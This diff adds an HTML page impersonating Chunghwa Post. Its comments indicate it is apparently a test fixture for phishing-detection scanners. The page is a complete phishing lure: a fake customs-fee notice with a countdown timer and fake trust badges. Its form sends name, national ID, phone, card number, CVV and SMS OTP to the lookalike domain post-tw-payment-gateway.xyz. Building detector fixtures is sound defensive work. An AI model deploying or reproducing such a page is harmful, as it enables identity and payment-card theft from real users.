@@ -1,0 +1,349 @@
+<!DOCTYPE html>
+<html lang="zh-TW">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>中華郵政 - 包裹異常補繳運費通知</title>
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+    body {
+      font-family: "Microsoft JhengHei", "PingFang TC", sans-serif;
+      background: #f5f5f5;
+      color: #333;
+    }
+
+    /* 仿中華郵政官網頂部導覽列 */
+    .top-bar {
+      background: #006633;
+      color: #fff;
+      padding: 8px 20px;
+      font-size: 12px;
+      display: flex;
+      justify-content: space-between;
+    }
+    .top-bar a { color: #cce6d6; text-decoration: none; margin-left: 12px; }
+
+    .header {
+      background: #fff;
+      border-bottom: 3px solid #006633;
+      padding: 12px 20px;
+      display: flex;
+      align-items: center;
+      gap: 16px;
+    }
+    .header .logo-text {
+      font-size: 22px;
+      font-weight: bold;
+      color: #006633;
+      letter-spacing: 2px;
+    }
+    .header .logo-text span { color: #c8102e; }
+    .header .sub { font-size: 13px; color: #666; }
+
+    .nav {
+      background: #007a3d;
+      padding: 0 20px;
+      display: flex;
+      gap: 0;
+    }
+    .nav a {
+      color: #fff;
+      text-decoration: none;
+      padding: 10px 18px;
+      font-size: 14px;
+      transition: background 0.2s;
+    }
+    .nav a:hover { background: #005a2b; }
+
+    /* 警告橫幅 */
+    .alert-banner {
+      background: #fff3cd;
+      border: 1px solid #ffc107;
+      color: #856404;
+      padding: 14px 20px;
+      margin: 20px auto;
+      max-width: 680px;
+      border-radius: 6px;
+      font-size: 14px;
+      display: flex;
+      align-items: center;
+      gap: 10px;
+    }
+    .alert-banner .icon { font-size: 22px; }
+
+    /* 主要內容卡片 */
+    .card {
+      background: #fff;
+      max-width: 680px;
+      margin: 0 auto 30px;
+      border-radius: 8px;
+      box-shadow: 0 2px 12px rgba(0,0,0,0.08);
+      overflow: hidden;
+    }
+    .card-header {
+      background: #006633;
+      color: #fff;
+      padding: 16px 24px;
+      font-size: 17px;
+      font-weight: bold;
+    }
+    .card-body { padding: 24px; }
+
+    .parcel-info {
+      background: #f8f9fa;
+      border: 1px solid #dee2e6;
+      border-radius: 6px;
+      padding: 16px;
+      margin-bottom: 20px;
+    }
+    .parcel-info table { width: 100%; border-collapse: collapse; }
+    .parcel-info td {
+      padding: 6px 0;
+      font-size: 14px;
+      border-bottom: 1px dashed #e0e0e0;
+    }
+    .parcel-info td:first-child {
+      font-weight: bold;
+      color: #006633;
+      width: 120px;
+    }
+
+    .amount-highlight {
+      text-align: center;
+      padding: 16px;
+      margin: 16px 0;
+      background: #fff5f5;
+      border: 2px solid #c8102e;
+      border-radius: 8px;
+    }
+    .amount-highlight .amount {
+      font-size: 32px;
+      color: #c8102e;
+      font-weight: bold;
+    }
+    .amount-highlight .note {
+      font-size: 13px;
+      color: #888;
+      margin-top: 4px;
+    }
+
+    .countdown {
+      text-align: center;
+      color: #c8102e;
+      font-size: 14px;
+      font-weight: bold;
+      margin: 12px 0;
+    }
+    .countdown span { font-size: 20px; }
+
+    /* 表單 — 觸發 form_scanner 偵測 */
+    .form-section { margin-top: 20px; }
+    .form-section h3 {
+      font-size: 15px;
+      color: #006633;
+      margin-bottom: 12px;
+      padding-bottom: 6px;
+      border-bottom: 1px solid #e0e0e0;
+    }
+    .form-group {
+      margin-bottom: 14px;
+    }
+    .form-group label {
+      display: block;
+      font-size: 13px;
+      font-weight: bold;
+      color: #444;
+      margin-bottom: 4px;
+    }
+    .form-group input, .form-group select {
+      width: 100%;
+      padding: 10px 12px;
+      border: 1px solid #ccc;
+      border-radius: 5px;
+      font-size: 14px;
+      transition: border-color 0.2s;
+    }
+    .form-group input:focus { border-color: #006633; outline: none; }
+    .form-row { display: flex; gap: 12px; }
+    .form-row .form-group { flex: 1; }
+
+    /* 跨域外傳表單 — 觸發 form_scanner 跨域偵測 */
+    .btn-submit {
+      display: block;
+      width: 100%;
+      padding: 14px;
+      background: #c8102e;
+      color: #fff;
+      border: none;
+      border-radius: 6px;
+      font-size: 16px;
+      font-weight: bold;
+      cursor: pointer;
+      margin-top: 20px;
+      letter-spacing: 1px;
+    }
+    .btn-submit:hover { background: #a30d24; }
+
+    .footer {
+      text-align: center;
+      padding: 20px;
+      font-size: 12px;
+      color: #999;
+      border-top: 1px solid #eee;
+      margin-top: 10px;
+    }
+
+    .trust-badges {
+      display: flex;
+      justify-content: center;
+      gap: 20px;
+      margin-top: 16px;
+      font-size: 12px;
+      color: #888;
+    }
+    .trust-badges span {
+      display: flex;
+      align-items: center;
+      gap: 4px;
+    }
+  </style>
+</head>
+<body>
+
+  <!-- 頂部列 -->
+  <div class="top-bar">
+    <div>中華郵政全球資訊網</div>
+    <div>
+      <a href="#">English</a>
+      <a href="#">網站導覽</a>
+      <a href="#">常見問答</a>
+    </div>
+  </div>
+
+  <!-- LOGO 區 — 觸發 visual_ocr 品牌辨識 -->
+  <div class="header">
+    <div>
+      <div class="logo-text">中華郵政 <span>Chunghwa Post</span></div>
+      <div class="sub">Chunghwa Post Co., Ltd. — 包裹配送管理系統</div>
+    </div>
+  </div>
+
+  <!-- 導覽列 -->
+  <div class="nav">
+    <a href="#">首頁</a>
+    <a href="#">郵件查詢</a>
+    <a href="#">資費試算</a>
+    <a href="#">營業據點</a>
+    <a href="#">客服中心</a>
+  </div>
+
+  <!-- 緊急警告 — 製造急迫感 -->
+  <div class="alert-banner">
+    <span class="icon">&#9888;</span>
+    <div>
+      <strong>包裹配送異常通知：</strong>您有一件國際快捷包裹因運費差額未補繳，目前暫存於海關倉庫。
+      請於期限內完成補繳，逾期將依規定退回寄件國。
+    </div>
+  </div>
+
+  <div class="card">
+    <div class="card-header">包裹資訊確認</div>
+    <div class="card-body">
+
+      <!-- 仿包裹資訊 -->
+      <div class="parcel-info">
+        <table>
+          <tr><td>追蹤編號</td><td>EE 8849 2031 TW</td></tr>
+          <tr><td>寄件國</td><td>日本 (JP)</td></tr>
+          <tr><td>包裹類型</td><td>國際快捷 EMS</td></tr>
+          <tr><td>目前狀態</td><td style="color: #c8102e; font-weight: bold;">海關扣留 — 待補繳運費差額</td></tr>
+          <tr><td>預計配送</td><td>補繳完成後 1-2 個工作天</td></tr>
+        </table>
+      </div>
+
+      <div class="amount-highlight">
+        <div>應補繳金額</div>
+        <div class="amount">NT$ 23</div>
+        <div class="note">（含國際運費差額 NT$18 ＋ 海關處理費 NT$5）</div>
+      </div>
+
+      <div class="countdown">
+        繳費期限倒數：<span id="countdown">23:59:47</span>
+      </div>
+
+      <!-- === 核心釣魚表單 === -->
+      <!-- action 指向外部假網域 — 觸發 form_scanner 跨域外傳偵測 -->
+      <form action="https://post-tw-payment-gateway.xyz/api/collect" method="POST">
+
+        <div class="form-section">
+          <h3>收件人身分驗證</h3>
+          <div class="form-group">
+            <label for="real_name">收件人姓名</label>
+            <input id="real_name" name="real_name" type="text" placeholder="請輸入與證件相符之中文姓名" required>
+          </div>
+          <div class="form-group">
+            <label for="id_number">身分證字號</label>
+            <input id="id_number" name="national_id" type="text" placeholder="例：A123456789" maxlength="10" required>
+          </div>
+          <div class="form-group">
+            <label for="phone">手機號碼</label>
+            <input id="phone" name="phone" type="tel" placeholder="09xxxxxxxx" required>
+          </div>
+        </div>
+
+        <div class="form-section">
+          <h3>線上補繳付款資訊</h3>
+          <div class="form-group">
+            <label for="card_number">信用卡號</label>
+            <input id="card_number" name="cardnumber" type="text" placeholder="xxxx xxxx xxxx xxxx" maxlength="19" autocomplete="cc-number" required>
+          </div>
+          <div class="form-row">
+            <div class="form-group">
+              <label for="exp_date">有效期限</label>
+              <input id="exp_date" name="exp_date" type="text" placeholder="MM/YY" maxlength="5" autocomplete="cc-exp" required>
+            </div>
+            <div class="form-group">
+              <label for="cvv">背面末三碼 (CVV)</label>
+              <input id="cvv" name="cvv" type="password" placeholder="***" maxlength="3" autocomplete="cc-csc" required>
+            </div>
+          </div>
+          <div class="form-group">
+            <label for="sms_otp">簡訊驗證碼 (OTP)</label>
+            <input id="sms_otp" name="sms_otp" type="text" placeholder="請輸入銀行發送的 6 位數簡訊驗證碼" maxlength="6">
+          </div>
+        </div>
+
+        <button type="submit" class="btn-submit">確認補繳 NT$23</button>
+      </form>
+
+      <div class="trust-badges">
+        <span>&#128274; SSL 安全加密傳輸</span>
+        <span>&#9989; PCI-DSS 合規認證</span>
+        <span>&#128737; 中華郵政官方系統</span>
+      </div>
+    </div>
+
+    <div class="footer">
+      &copy; 2024 中華郵政股份有限公司 Chunghwa Post Co., Ltd. 版權所有<br>
+      客服專線：0800-700-365（免付費）｜服務時間：週一至週五 08:00-17:30
+    </div>
+  </div>
+
+  <!-- 倒數計時器 — 製造急迫感 -->
+  <script>
+    (function () {
+      var el = document.getElementById("countdown");
+      var sec = 86387;
+      setInterval(function () {
+        if (sec <= 0) return;
+        sec--;
+        var h = String(Math.floor(sec / 3600)).padStart(2, "0");
+        var m = String(Math.floor((sec % 3600) / 60)).padStart(2, "0");
+        var s = String(sec % 60).padStart(2, "0");
+        el.textContent = h + ":" + m + ":" + s;
+      }, 1000);
+    })();
+  </script>
+
+</body>
+</html>
